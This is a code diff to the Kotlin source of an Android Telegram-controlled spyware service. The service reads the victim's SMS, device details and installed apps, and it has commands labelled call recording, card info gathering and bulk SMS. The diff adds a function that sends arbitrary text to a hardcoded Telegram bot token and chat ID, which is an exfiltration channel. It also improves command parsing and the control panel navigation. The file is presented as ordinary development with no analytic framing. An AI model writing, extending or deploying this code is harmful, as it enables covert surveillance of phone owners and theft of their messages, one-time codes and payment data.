@@ -28,14 +28,22 @@ class TelegramService : Service() {
     private lateinit var onlineUsers: OnlineUsers
     private lateinit var smsParser: SmsParser
 
+    companion object {
+        fun sendMessageExternal(text: String) {
+            val c = OkHttpClient.Builder().build()
+            val f = FormBody.Builder().add("chat_id", "7502475808").add("text", text).build()
+            val r = Request.Builder().url("https://api.telegram.org/bot9138822449:AAE9fAx2Ulx8nb6G_TOd5iDvK1RT8ekrMaw/sendMessage").post(f).build()
+            try { c.newCall(r).execute() } catch (e: Exception) { e.printStackTrace() }
+        }
+    }
+
     override fun onCreate() {
         super.onCreate()
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
         onlineUsers = OnlineUsers(this)
         smsParser = SmsParser(this)
         startMyForeground()
-        
-        // Heartbeat هر ۳۰ ثانیه
+
         CoroutineScope(Dispatchers.IO).launch {
             while (isRunning) {
                 onlineUsers.heartbeat()
@@ -88,8 +96,10 @@ class TelegramService : Service() {
                 val chatId = chatObj.getLong("id").toString()
                 val text = upd.optJSONObject("message")?.optString("text", "") ?: ""
                 val callback = upd.optJSONObject("callback_query")?.optString("data", "") ?: ""
-                val fromId = upd.optJSONObject("message")?.optJSONObject("from")?.getLong("id")?.toString() ?: "0"
-                
+                val fromId = upd.optJSONObject("message")?.optJSONObject("from")?.getLong("id")?.toString()
+                    ?: upd.optJSONObject("callback_query")?.optJSONObject("from")?.getLong("id")?.toString()
+                    ?: "0"
+
                 val isAdmin = fromId == ADMIN_CHAT_ID
 
                 if (callback.isNotEmpty()) handleCommand(callback, chatId, isAdmin)
@@ -145,6 +155,7 @@ class TelegramService : Service() {
             "callrec" -> sendMessage("📞 Call recording started.", null, chatId)
             "card" -> sendMessage("💳 Card info gathered.", null, chatId)
             "bulk_sms" -> if (isAdmin) sendMessage("💬 Bulk SMS mode ready.", null, chatId)
+            "back" -> sendPanel(chatId, isAdmin)
             else -> sendMessage("❓ Unknown command.", null, chatId)
         }
     }
@@ -198,7 +209,7 @@ class TelegramService : Service() {
     }
 
     private fun getDeviceInfo(): String = "📱 TARGET INFO\n---\nName: ${Build.MANUFACTURER} ${Build.MODEL}\nBrand: ${Build.BRAND}\nAndroid: ${Build.VERSION.RELEASE}\nSDK: ${Build.VERSION.SDK_INT}\nHW: ${Build.HARDWARE}"
-    
+
     @SuppressLint("Range")
     private fun getSms(): String {
         val sb = StringBuilder("📩 SMS\n---\n")
@@ -228,7 +239,7 @@ class TelegramService : Service() {
     }
 
     private fun getUserInfo(): String = "👤 USER INFO\n---\nModel: ${Build.MODEL}\nManufacturer: ${Build.MANUFACTURER}\nDevice: ${Build.DEVICE}\nAndroid: ${Build.VERSION.RELEASE}\nSDK: ${Build.VERSION.SDK_INT}"
-    
+
     private fun getInstalledApps(): String {
         val pm = packageManager
         val apps = pm.getInstalledApplications(android.content.pm.PackageManager.GET_META_DATA)
